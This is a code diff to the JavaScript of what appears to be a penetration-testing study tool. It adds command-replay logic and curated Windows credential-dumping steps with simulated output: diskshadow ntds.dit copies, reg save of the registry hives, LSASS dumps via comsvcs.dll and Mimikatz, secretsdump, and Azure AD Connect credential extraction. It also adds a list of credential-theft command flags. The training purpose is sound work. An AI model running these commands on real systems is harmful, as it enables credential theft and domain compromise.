@@ -128,7 +128,7 @@
     'recon-smtp': 'Mail Services', 'smtp-open-relay': 'Mail Services', 'recon-mail': 'Mail Services', 'pop3-imap-read': 'Mail Services',
     'recon-ftp': 'File Shares', 'recon-ftp-banner': 'File Shares', 'nfs-enum': 'File Shares', 'recon-nfs-mounts': 'File Shares', 'nfs-to-foothold': 'File Shares', 'recon-rsync': 'File Shares', 'rsync-write-shell': 'File Shares', 'recon-tftp': 'File Shares', 'tftp-write-shell': 'File Shares', 'ftp-upload-webshell': 'File Shares', 'ftp-bounce': 'File Shares', 'svn-repo-enum': 'File Shares',
     'recon-finger': 'Legacy & Remote Access', 'recon-vnc': 'Legacy & Remote Access', 'vnc-desktop-shell': 'Legacy & Remote Access', 'recon-telnet': 'Legacy & Remote Access', 'telnet-login': 'Legacy & Remote Access', 'recon-rservices': 'Legacy & Remote Access', 'rservices-login': 'Legacy & Remote Access', 'recon-x11': 'Legacy & Remote Access', 'x11-keylog': 'Legacy & Remote Access', 'ssh-key-troubleshoot': 'Legacy & Remote Access',
-    'vsftpd-backdoor': 'Service Exploits (CVE)', 'proftpd-modcopy': 'Service Exploits (CVE)', 'samba-usermap': 'Service Exploits (CVE)', 'smbghost': 'Service Exploits (CVE)', 'bluekeep': 'Service Exploits (CVE)', 'freeswitch-esl': 'Service Exploits (CVE)', 'jdwp-debug': 'Service Exploits (CVE)', 'aerospike-udf': 'Service Exploits (CVE)', 'wifi-mouse-rce': 'Service Exploits (CVE)', 'unrealircd-backdoor': 'Service Exploits (CVE)', 'distccd-rce': 'Service Exploits (CVE)', 'activemq-openwire-rce': 'Service Exploits (CVE)', 'james-admin-rce': 'Service Exploits (CVE)',
+    'vsftpd-backdoor': 'Service Exploits (CVE)', 'proftpd-modcopy': 'Service Exploits (CVE)', 'samba-usermap': 'Service Exploits (CVE)', 'smbghost': 'Service Exploits (CVE)', 'bluekeep': 'Service Exploits (CVE)', 'freeswitch-esl': 'Service Exploits (CVE)', 'jdwp-debug': 'Service Exploits (CVE)', 'aerospike-udf': 'Service Exploits (CVE)', 'wifi-mouse-rce': 'Service Exploits (CVE)', 'mobile-mouse-rce': 'Service Exploits (CVE)', 'unrealircd-backdoor': 'Service Exploits (CVE)', 'distccd-rce': 'Service Exploits (CVE)', 'activemq-openwire-rce': 'Service Exploits (CVE)', 'james-admin-rce': 'Service Exploits (CVE)',
     // creds lane
     'crack-identify': 'Hash Cracking', 'crack-hash-troubleshoot': 'Hash Cracking', 'crack-ntlm': 'Hash Cracking', 'crack-netntlmv2': 'Hash Cracking', 'crack-kerberoast': 'Hash Cracking',
     'crack-asrep-offline': 'Hash Cracking', 'crack-shadow': 'Hash Cracking', 'crack-mscache2': 'Hash Cracking', 'crack-archive': 'Hash Cracking', 'crack-modular-hash': 'Hash Cracking',
@@ -1237,15 +1237,20 @@
         deepLink: { id: 'sebackup-serestore', title: 'SeBackupPrivilege / Backup Operators Abuse' },
         steps: [
           { title: 'Step 1: Automated Remote Backup Operator Dump (-M backup_operator)', tool: 'nxc', where: 'local', run: "nxc smb 10.10.10.10 -u svc_backup -p 'Backup2025!' -M backup_operator", out: "BACKUP_OP  10.10.10.10  445  DC01  [+] Copying SAM, SYSTEM, SECURITY and NTDS.dit via SeBackupPrivilege\nBACKUP_OP  10.10.10.10  445  DC01  Administrator:500:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::", sig: 'Administrator:500:', teach: 'NetExec\'s backup_operator module automates the remote registry/NTDS backup and extraction.' },
-          { title: 'Step 2: Offline Secretsdump Against Pulled NTDS.dit + SYSTEM Files', tool: 'impacket-secretsdump', where: 'local', run: 'impacket-secretsdump -ntds ntds.dit -system SYSTEM LOCAL', out: "[*] Dumping Domain Credentials (domain\\uid:rid:lmhash:nthash)\nAdministrator:500:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::", sig: 'Administrator:500:', teach: 'If you used diskshadow /s script.txt on the DC to copy ntds.dit and reg save HKLM\\SYSTEM, parse both files offline with LOCAL.' }
+          { title: 'Step 2: Create VSS Shadow Copy on DC (diskshadow)', tool: 'diskshadow', where: 'host', run: 'diskshadow /s C:\\Windows\\Temp\\dshadow.txt', out: "Microsoft DiskShadow version 1.0\n-> add volume C: alias vss\n-> create\nAlias vss for shadow ID {8a192b10-...} set as environment variable.\n-> exec \"cmd.exe\" /c copy %vss%\\Windows\\NTDS\\ntds.dit C:\\Windows\\Temp\\ntds.dit\n        1 file(s) copied.", sig: '1 file(s) copied.', teach: 'diskshadow /s executes a script that snapshots C: and copies the locked ntds.dit database out of the shadow volume.' },
+          { title: 'Step 3: Offline Secretsdump Against Pulled SAM/SYSTEM/SECURITY Hives', tool: 'impacket-secretsdump', where: 'local', run: 'impacket-secretsdump -sam sam.hiv -system system.hiv -security security.hiv LOCAL', out: "[*] Target system bootKey: 0x4f91a20e88c319b0...\n[*] Dumping local SAM hashes (uid:rid:lmhash:nthash)\nAdministrator:500:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::\n[*] Dumping cached domain logon information (domain/username:hash)", sig: 'Administrator:500:', teach: 'Offline LOCAL mode decrypts saved SAM, SYSTEM, and SECURITY hives on Kali without network traffic.' },
+          { title: 'Step 4: Offline Secretsdump Against Pulled NTDS.dit + SYSTEM Files', tool: 'impacket-secretsdump', where: 'local', run: 'impacket-secretsdump -ntds ntds.dit -system SYSTEM LOCAL', out: "[*] Dumping Domain Credentials (domain\\uid:rid:lmhash:nthash)\nAdministrator:500:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::", sig: 'Administrator:500:', teach: 'If you used diskshadow /s script.txt on the DC to copy ntds.dit and reg save HKLM\\SYSTEM, parse both files offline with LOCAL.' }
         ]
       },
       {
-        stage: 's3', label: 'On-Target Interactive Shell: Mimikatz LSASS & Azure AD Connect', toolsLabel: 'mimikatz.exe / Azure-AD-Connect.ps1', locus: 'ON-TARGET',
+        stage: 's3', label: 'On-Target Interactive Shell: Registry Hives, comsvcs.dll, Mimikatz & Azure AD Connect', toolsLabel: 'reg save / comsvcs.dll / mimikatz.exe / Azure-AD-Connect.ps1', locus: 'ON-TARGET',
         prereqNote: 'Needs: High-Integrity Admin or SYSTEM Foothold Shell',
-        when: 'Use when you have an interactive Administrator/SYSTEM shell on the Windows target and want to extract live logon passwords, Kerberos tickets, or Azure AD Connect sync credentials.',
+        when: 'Use when you have an interactive Administrator/SYSTEM shell on the Windows target and want to save registry hives, dump LSASS with built-in comsvcs.dll or Mimikatz, or extract Azure AD Connect sync credentials.',
         steps: [
-          { title: 'Step 1: Enable SeDebugPrivilege & Dump LSASS Logon Passwords', tool: 'mimikatz', where: 'host', run: '.\\mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" "exit"', out: "Privilege '20' OK\nAuthentication Id : 0 ; 419283\nUser Name         : adm_bob\nDomain            : ACME\n        * NTLM     : 58a478135a93ac3bf058a5ea0e8fdb71", sig: 'NTLM     : 58a478135a93ac3bf058a5ea0e8fdb71', teach: 'privilege::debug enables SeDebugPrivilege so sekurlsa::logonpasswords can read LSASS process memory.' }
+          { title: 'Step 1: Save SAM, SYSTEM & SECURITY Hives with Built-In reg.exe', tool: 'cmd', where: 'host', run: 'cmd /c "reg save HKLM\\SAM sam.hiv /y & reg save HKLM\\SYSTEM system.hiv /y & reg save HKLM\\SECURITY security.hiv /y"', out: "The operation completed successfully.\nThe operation completed successfully.\nThe operation completed successfully.", sig: 'The operation completed successfully.', teach: 'Built-in reg.exe exports all three hives without staging any binary; download them in Evil-WinRM and run impacket-secretsdump -sam sam.hiv -system system.hiv -security security.hiv LOCAL.' },
+          { title: 'Step 2: Dump LSASS Memory with Native comsvcs.dll MiniDump', tool: 'powershell', where: 'host', run: '$p=(Get-Process lsass).Id; rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump $p C:\\Windows\\Temp\\lsass.dmp full; Get-Item C:\\Windows\\Temp\\lsass.dmp', out: "Directory: C:\\Windows\\Temp\nMode                 LastWriteTime         Length Name\n----                 -------------         ------ ----\n-a----        10/24/2026   8:19 PM       48192512 lsass.dmp", sig: 'lsass.dmp', teach: 'comsvcs.dll is a Microsoft-signed DLL present on every Windows install; parse lsass.dmp offline on Kali with pypykatz lsa minidump lsass.dmp.' },
+          { title: 'Step 3: Enable SeDebugPrivilege & Dump LSASS Logon Passwords (Mimikatz)', tool: 'mimikatz', where: 'host', run: '.\\mimikatz.exe "privilege::debug" "token::elevate" "sekurlsa::logonpasswords" "lsadump::sam" "lsadump::secrets" "exit"', out: "Privilege '20' OK\nAuthentication Id : 0 ; 419283\nUser Name         : adm_bob\nDomain            : ACME\n        * NTLM     : 58a478135a93ac3bf058a5ea0e8fdb71", sig: 'NTLM     : 58a478135a93ac3bf058a5ea0e8fdb71', teach: 'privilege::debug enables SeDebugPrivilege so sekurlsa::logonpasswords and lsadump::sam can extract live credentials and SAM hashes.' },
+          { title: 'Step 4: Extract Azure AD Connect MSOL Sync Credentials', tool: 'powershell', where: 'host', run: 'Import-Module .\\Azure-AD-Connect.ps1; Azure-AD-Connect -server localhost -db ADSync', out: "Domain: acme.internal\nUsername: MSOL_98a1f02b4c11\nPassword: d9!kL0#pQ2$vM8&zR4*wX1", sig: 'MSOL_', teach: 'The MSOL_ synchronization account typically holds DCSync replication rights in on-premises Active Directory.' }
         ]
       }
     ],
@@ -1819,12 +1824,12 @@
   }
 
   function stripPrompt(s) { return String(s || '').replace(/^\s*(kali\$|target\$|PS C:\\[^>]*>|C:\\[^>]*>|root@[^\s#]*[#$]|[#$])\s*/, '').trim(); }
-  var _ACT_FLAGS = ['--shares', '--rid-brute', '--pass-pol', '--local-groups', '--groups', '--users', '--active-users', '--laps', '--gmsa', '--sam', '--lsa', '--ntds', '--dpapi', '--asreproast', '--kerberoasting', '--bloodhound', '--trusted-for-delegation', '--find-delegation', '--admin-count', '--password-not-required', '--loggedon-users', '--sessions', '--disks', '--computers', '--gen-relay-list', '--spider', '--screenshot', '--nla-screenshot', '--ls', '--sudo-check', '-x', '-X', '-q', '-L', 'enumdomusers', 'querydominfo', 'lookupnames'];
+  var _ACT_FLAGS = ['--shares', '--rid-brute', '--pass-pol', '--local-groups', '--groups', '--users', '--active-users', '--laps', '--gmsa', '--sam', '--lsa', '--ntds', '--dpapi', '--asreproast', '--kerberoasting', '--bloodhound', '--trusted-for-delegation', '--find-delegation', '--admin-count', '--password-not-required', '--loggedon-users', '--sessions', '--disks', '--computers', '--gen-relay-list', '--spider', '--screenshot', '--nla-screenshot', '--ls', '--sudo-check', '-x', '-X', '-q', '-L', 'enumdomusers', 'querydominfo', 'lookupnames', '-just-dc', '-just-dc-user', '-just-dc-ntlm', '-sam', '-ntds', 'LOCAL', 'reg save', 'comsvcs.dll', 'diskshadow', 'Azure-AD-Connect', '-request', '-outputfile', '-request-user', 'get writable', 'add groupMember', 'set password', 'remove uac', 'add dcsync', 'set owner', 'add genericAll'];
   function _cmdSig(raw) {
     var s = stripPrompt(String(raw || '')).replace(/^\s*(?:sudo|proxychains4?|stdbuf\s+\S+|timeout\s+\S+|\w+=\S+)\s+/i, '').trim();
     var parts = s.split(/\s+/);
     var first = (parts[0] || '').replace(/^.*[/\\]/, '').toLowerCase();
-    if ((first === 'python' || first === 'python3' || first === 'perl' || first === 'ruby' || first === 'bash' || first === 'sh') && parts[1]) {
+    if ((first === 'python' || first === 'python3' || first === 'perl' || first === 'ruby' || first === 'bash' || first === 'sh') && parts[1] && parts[1].charAt(0) !== '-') {
       first = parts[1].replace(/^.*[/\\]/, '').toLowerCase();
     }
     first = first.replace(/^impacket-/, '').replace(/\.(?:py|exe|sh|ps1|pl|rb)$/i, '');
@@ -1837,23 +1842,55 @@
     var flags = [];
     _ACT_FLAGS.forEach(function (fl) {
       var escFl = fl.replace(/[.*+?^${}()|[\]\\]/g, '\\$&');
-      if (new RegExp('(?:^|\\s)' + escFl + '(?:\\s|=|$)', 'i').test(s)) flags.push(fl.toLowerCase());
+      if (new RegExp('(?:^|\\s|")' + escFl + '(?:\\s|=|"|$)', 'i').test(s)) flags.push(fl.toLowerCase());
     });
     flags.sort();
     return { exec: first, proto: proto, mods: mods, flags: flags };
   }
+  function _findBestCand(targetRun, cands) {
+    var tSig = _cmdSig(targetRun);
+    if (!tSig.exec) return null;
+    var filledTarget = stripPrompt(_fillSampleTokens(targetRun));
+    var best = null, bestScore = -1;
+    cands.forEach(function (c) {
+      var cSig = _cmdSig(c.cmd);
+      if (!cSig.exec || tSig.exec !== cSig.exec) return;
+      if (tSig.exec === 'nxc' && tSig.proto && cSig.proto && tSig.proto !== cSig.proto) return;
+      if (tSig.mods.join(',') !== cSig.mods.join(',')) {
+        var sharedMod = tSig.mods.filter(function (x) { return cSig.mods.indexOf(x) >= 0; });
+        if (!sharedMod.length) return;
+      }
+      if (tSig.flags.join(',') !== cSig.flags.join(',')) {
+        var sharedFl = tSig.flags.filter(function (x) { return cSig.flags.indexOf(x) >= 0; });
+        if ((tSig.flags.length || cSig.flags.length) && !sharedFl.length) return;
+      }
+      var score = 20;
+      if (stripPrompt(c.cmd) === filledTarget) score += 50;
+      tSig.mods.forEach(function (x) { if (cSig.mods.indexOf(x) >= 0) score += 15; });
+      tSig.flags.forEach(function (x) { if (cSig.flags.indexOf(x) >= 0) score += 8; });
+      score -= Math.abs(tSig.mods.length - cSig.mods.length) * 3;
+      score -= Math.abs(tSig.flags.length - cSig.flags.length) * 3;
+      if (score > bestScore) { bestScore = score; best = c; }
+    });
+    return best;
+  }
   function _fillSampleTokens(cmd) {
+    var s = String(cmd || '');
+    var isLinuxCmd = /\b(?:cat|find|ip\s+-4|uname|id\b|\/root|\/home|\/etc)\b/.test(s) && !/\b(?:ipconfig|type\b|Get-Content|C:\\)/i.test(s);
     var map = {
-      target: '10.10.10.10', dc_ip: '10.10.10.10', dc_fqdn: 'DC01.acme.internal', hostname: 'DC01',
+      target: '10.10.10.10', dc_ip: '10.10.10.10', dc_fqdn: 'DC01.acme.internal', hostname: isLinuxCmd ? 'target' : 'DC01',
       domain: 'acme.internal', basedn: 'DC=acme,DC=internal', base_dn: 'DC=acme,DC=internal',
       user: 'jbloggs', username: 'jbloggs', dauser: 'Administrator',
       password: 'Autumn2026!', nthash: '8846f7eaee8fb117ad06bdd830b7586c', dahash: '31d6cfe0d16ae931b73c59d7e0c089c0',
       lhost: '10.10.14.5', attacker_ip: '10.10.14.5', lport: '4444', port: '80', url: 'http://10.10.10.10',
       share: 'Users', userlist: 'users.txt', hashfile: 'hashes.txt', wordlist: '/usr/share/wordlists/rockyou.txt',
-      flag_path_local: 'C:\\Users\\jbloggs\\Desktop\\local.txt', flag_path_root: 'C:\\Users\\Administrator\\Desktop\\proof.txt',
+      flag_path_local: isLinuxCmd ? '/home/jbloggs/local.txt' : 'C:\\Users\\jbloggs\\Desktop\\local.txt',
+      flag_path_root: isLinuxCmd ? '/root/proof.txt' : 'C:\\Users\\Administrator\\Desktop\\proof.txt',
+      flag_inames_linux: "-iname 'local.txt' -o -iname 'user.txt' -o -iname 'proof.txt' -o -iname 'root.txt'",
+      flag_names_windows: 'local.txt,user.txt,proof.txt,root.txt',
       target_sam: 'svc_adm', group: 'Domain Admins', template: 'User'
     };
-    return String(cmd || '').replace(/\{\{([a-zA-Z0-9_]+)(?:\|([^}]*))?\}\}/g, function (_, k, defV) {
+    return s.replace(/\{\{([a-zA-Z0-9_]+)(?:\|([^}]*))?\}\}/g, function (_, k, defV) {
       return map[k] || defV || ('<' + k + '>');
     });
   }
@@ -1882,18 +1919,29 @@
       teach: teach
     };
   }
-  function replayFor(moveId, cmdIdx, cmdText) {
+  function replayFor(moveId, cmdIdx, cmdText, opts) {
     var cell = cellFor(moveId); if (!cell) return null;
     var m = byId(moveId), fx = fixtures()[moveId] || null;
+    var isPackIdx = !!(opts && opts.fromPackCommand);
 
     var matchedCmd = null;
-    if (cmdIdx !== undefined && cmdIdx !== null) {
-      cell.commands.forEach(function (c) { if (String(c.cmdIdx) === String(cmdIdx)) matchedCmd = c; });
-    } else if (cell.commands.length && cell.commands[0].steps && cell.commands[0].steps.length) {
-      matchedCmd = cell.commands[0];
+    if (!isPackIdx) {
+      if (cmdIdx !== undefined && cmdIdx !== null) {
+        cell.commands.forEach(function (c) { if (String(c.cmdIdx) === String(cmdIdx)) matchedCmd = c; });
+      } else if (cell.commands.length && cell.commands[0].steps && cell.commands[0].steps.length) {
+        matchedCmd = cell.commands[0];
+      }
+      if (matchedCmd && matchedCmd.steps && matchedCmd.steps.length && cmdText && m && m.commands && m.commands[cmdIdx]) {
+        var packSig = _cmdSig(m.commands[cmdIdx].run || '');
+        var stepSig = _cmdSig(matchedCmd.steps[0].command || matchedCmd.rawRun || '');
+        if (packSig.exec && stepSig.exec && (packSig.exec !== stepSig.exec || packSig.mods.join(',') !== stepSig.mods.join(','))) {
+          matchedCmd = null;
+          isPackIdx = true;
+        }
+      }
     }
 
-    if (matchedCmd && matchedCmd.steps && matchedCmd.steps.length) {
+    if (!isPackIdx && matchedCmd && matchedCmd.steps && matchedCmd.steps.length) {
       var st0 = matchedCmd.steps[0];
       var allLines = [];
       matchedCmd.steps.forEach(function (st) {
@@ -1917,6 +1965,7 @@
         multi: matchedCmd.steps.length > 1,
         outputLines: allLines,
         hasOutput: allLines.length > 0,
+        syntheticOutput: false,
         signal: matchedCmd.signal || st0.sig || (fx && fx.signal) || '',
         teach: matchedCmd.teach || st0.teach || (fx && fx.teach) || '',
         proves: cell.proves, opens: (cell.opens[0] || {}).title || '', next: laneNext(moveId),
@@ -1953,6 +2002,7 @@
           switches: hStep.switches, tokens: hStep.tokens,
           steps: [hStep], multi: false,
           outputLines: hStep.outputLines, hasOutput: hStep.outputLines.length > 0,
+          syntheticOutput: false,
           signal: matchedHow.demoSig || (fx && fx.signal) || '',
           teach: matchedHow.note || (fx && fx.teach) || '',
           proves: cell.proves, opens: (cell.opens[0] || {}).title || '', next: laneNext(moveId),
@@ -1963,9 +2013,25 @@
     if (cmdIdx !== undefined && cmdIdx !== null && m && m.commands && m.commands[cmdIdx]) {
       var rawCmdObj = m.commands[cmdIdx];
       var rawRun = rawCmdObj.run || '';
-      var tSig = _cmdSig(rawRun);
       var L0 = cmdLocus(rawCmdObj);
       var cands = [];
+      var curatedList = STUDY_APPROACHES[moveId];
+      if (Array.isArray(curatedList)) {
+        curatedList.forEach(function (ap) {
+          (ap.steps || []).forEach(function (st) {
+            if (st && st.run && st.out) {
+              cands.push({
+                cmd: st.run,
+                out: st.out,
+                sig: st.sig || (fx && fx.signal) || '',
+                teach: st.teach || ap.when || (fx && fx.teach) || '',
+                where: st.where === 'host' ? 'host' : 'local',
+                tool: st.tool || rawCmdObj.tool || ''
+              });
+            }
+          });
+        });
+      }
       if (fx) {
         if (fx.steps && fx.steps.length) {
           fx.steps.forEach(function (s) {
@@ -1985,54 +2051,70 @@
           });
         }
       }
-      var best = null, bestScore = -1;
-      cands.forEach(function (c) {
-        var cSig = _cmdSig(c.cmd);
-        if (!tSig.exec || tSig.exec !== cSig.exec) return;
-        if (tSig.exec === 'nxc' && tSig.proto && cSig.proto && tSig.proto !== cSig.proto) return;
-        if (tSig.mods.join(',') !== cSig.mods.join(',')) {
-          var sharedMod = tSig.mods.filter(function (x) { return cSig.mods.indexOf(x) >= 0; });
-          if (!sharedMod.length) return;
-        }
-        if (tSig.flags.join(',') !== cSig.flags.join(',')) {
-          var sharedFl = tSig.flags.filter(function (x) { return cSig.flags.indexOf(x) >= 0; });
-          if ((tSig.flags.length || cSig.flags.length) && !sharedFl.length) return;
-        }
-        var score = 20;
-        tSig.mods.forEach(function (x) { if (cSig.mods.indexOf(x) >= 0) score += 10; });
-        tSig.flags.forEach(function (x) { if (cSig.flags.indexOf(x) >= 0) score += 5; });
-        if (score > bestScore) { bestScore = score; best = c; }
-      });
-      var vStep, vSig, vTeach;
+      var matchedCands = [];
+      var best = _findBestCand(rawRun, cands);
       if (best) {
-        var bLines = String(best.out || '').split('\n');
-        var bCmd = _fillSampleTokens(best.cmd || rawRun);
-        if (bLines.length && bCmd && stripPrompt(bLines[0]) === stripPrompt(bCmd)) bLines = bLines.slice(1);
-        vStep = { where: L0.label === 'ON-TARGET' ? 'host' : best.where, tool: best.tool || rawCmdObj.tool || '', command: bCmd, outputLines: bLines, note: rawCmdObj.note || '' };
-        vSig = best.sig;
-        vTeach = best.teach;
+        matchedCands.push(best);
+      } else if (/\s+(?:;|&&)\s+/.test(rawRun)) {
+        var subRuns = rawRun.split(/\s+(?:;|&&)\s+/);
+        subRuns.forEach(function (sr) {
+          var subBest = _findBestCand(sr, cands);
+          if (subBest && matchedCands.indexOf(subBest) === -1) matchedCands.push(subBest);
+        });
+      }
+      var vSteps = [], vSig = '', vTeach = '', isSynthetic = false;
+      if (matchedCands.length) {
+        matchedCands.forEach(function (mc, idxS) {
+          var bLines = String(mc.out || '').split('\n');
+          var bCmd = _fillSampleTokens(mc.cmd || rawRun);
+          if (bLines.length && bCmd && stripPrompt(bLines[0]) === stripPrompt(bCmd)) bLines = bLines.slice(1);
+          var stWhere = L0.label === 'ON-TARGET' ? 'host' : mc.where;
+          var stTool = mc.tool || rawCmdObj.tool || '';
+          var stObj = {
+            where: stWhere,
+            tool: stTool,
+            command: bCmd,
+            outputLines: bLines,
+            note: rawCmdObj.note || '',
+            prompt: detectPrompt(bCmd, stTool, stWhere, m && m.os),
+            switches: switchesFor(bCmd, stTool),
+            tokens: tokenizeCmd(bCmd, stTool),
+            sig: mc.sig || '',
+            teach: mc.teach || ''
+          };
+          vSteps.push(stObj);
+          if (idxS === 0) { vSig = mc.sig || ''; vTeach = mc.teach || ''; }
+        });
       } else {
+        isSynthetic = true;
         var syn = _synthVariantStep(m, cmdIdx, rawCmdObj, cmdText || rawRun, fx);
-        vStep = syn.step;
+        var vStep = syn.step;
         vSig = syn.sig;
         vTeach = syn.teach;
+        vStep.prompt = detectPrompt(vStep.command, vStep.tool, vStep.where, m && m.os);
+        vStep.switches = switchesFor(vStep.command, vStep.tool);
+        vStep.tokens = tokenizeCmd(vStep.command, vStep.tool);
+        vStep.sig = vSig || '';
+        vStep.teach = vTeach || '';
+        vSteps.push(vStep);
       }
-      vStep.prompt = detectPrompt(vStep.command, vStep.tool, vStep.where, m && m.os);
-      vStep.switches = switchesFor(vStep.command, vStep.tool);
-      vStep.tokens = tokenizeCmd(vStep.command, vStep.tool);
-      vStep.sig = vSig || '';
-      vStep.teach = vTeach || '';
+      var v0 = vSteps[0];
+      var allVLines = [];
+      vSteps.forEach(function (vs) {
+        (vs.outputLines || []).forEach(function (ln) { allVLines.push(ln); });
+      });
       return {
         id: cell.id, title: cell.title, phase: cell.phase, laneKey: cell.laneKey,
-        tool: vStep.tool || '',
-        toolsLabel: (matchedCmd && matchedCmd.toolsLabel) || vStep.tool || '',
+        tool: v0.tool || '',
+        toolsLabel: (matchedCmd && matchedCmd.toolsLabel) || v0.tool || '',
         label: (matchedCmd && matchedCmd.label) || synthApproachLabel(m, rawCmdObj, cmdIdx),
-        when: (matchedCmd && matchedCmd.when) || vStep.note || '',
-        locus: L0.label, tag: L0.tag, prompt: vStep.prompt,
-        command: vStep.command || '', note: vStep.note || '',
-        switches: vStep.switches, tokens: vStep.tokens,
-        steps: [vStep], multi: false,
-        outputLines: vStep.outputLines || [], hasOutput: (vStep.outputLines || []).length > 0,
+        when: (matchedCmd && matchedCmd.when) || v0.note || '',
+        locus: L0.label, tag: L0.tag, prompt: v0.prompt,
+        command: v0.command || '', note: v0.note || '',
+        switches: v0.switches, tokens: v0.tokens,
+        steps: vSteps, multi: vSteps.length > 1,
+        outputLines: allVLines, hasOutput: allVLines.length > 0,
+        syntheticOutput: isSynthetic,
         signal: vSig || '', teach: vTeach || '',
         proves: cell.proves, opens: (cell.opens[0] || {}).title || '', next: laneNext(moveId),
       };
@@ -2339,6 +2421,7 @@
     { key: 'p27017', tier: 'ports', port: '27017', short: '27017 MongoDB', proto: 'tcp', fam: 'db', label: 'MongoDB', signal: 'Historically no auth. If you can list the databases you can read them, and hashes and API keys sit in plain collections.', seed: ['mongo-enum', 'nosqli-regex-extract'] },
     { key: 'p61616', tier: 'ports', port: '61616/8161', short: '61616 ActiveMQ', proto: 'tcp', fam: 'web', label: 'Apache ActiveMQ (OpenWire)', signal: 'Message broker OpenWire transport (61616) and web console (8161). Unpatched brokers allow unauthenticated ClassPathXmlApplicationContext deserialization (CVE-2023-46604).', seed: ['activemq-openwire-rce'] },
     { key: 'p1978', tier: 'ports', port: '1978', short: '1978 WiFiMouse', proto: 'tcp', fam: 'remote', label: 'WiFi Mouse Server', signal: 'A phone-to-PC remote-control server. Its authentication is client-side only, so file-execution events can be sent unauthenticated to run a program as the logged-in desktop user.', seed: ['wifi-mouse-rce'] },
+    { key: 'p9099', tier: 'ports', port: '9099', short: '9099 MobileMouse', proto: 'tcp', fam: 'remote', label: 'Mobile Mouse Server', signal: 'A mobile desktop-input server listening on 9099. Unpatched Mobile Mouse 3.6.0.4 accepts unauthenticated client handshake and keyboard/launcher events to execute payloads as the logged-in desktop user.', seed: ['mobile-mouse-rce'] },
     { key: 'p3000', tier: 'ports', port: '3000-3003', short: '3000 Aerospike', proto: 'tcp', fam: 'db', label: 'Aerospike', signal: 'A high-speed database. Old versions let an unauthenticated client register a Lua user-defined function that runs OS commands as the aerospike service user.', seed: ['aerospike-udf', 'aerospike-udf-rce'] },
     { key: 'p8000', tier: 'ports', port: '8000/8787/5005', short: '8000 JDWP', proto: 'tcp', fam: 'remote', label: 'JDWP (Java debug)', signal: 'A Java Debug Wire Protocol port. Anyone who can reach it can invoke methods in the running JVM, which is code execution as the JVM user. Often bound to localhost, so reach it through a pivot.', seed: ['jdwp-debug'] },
     { key: 'p8021', tier: 'ports', port: '8021', short: '8021 FreeSWITCH', proto: 'tcp', fam: 'remote', label: 'FreeSWITCH Event Socket', signal: 'The control socket of the FreeSWITCH VoIP server. With the default ClueCon password and no ACL, any client can run OS commands through its API.', seed: ['freeswitch-esl'] },
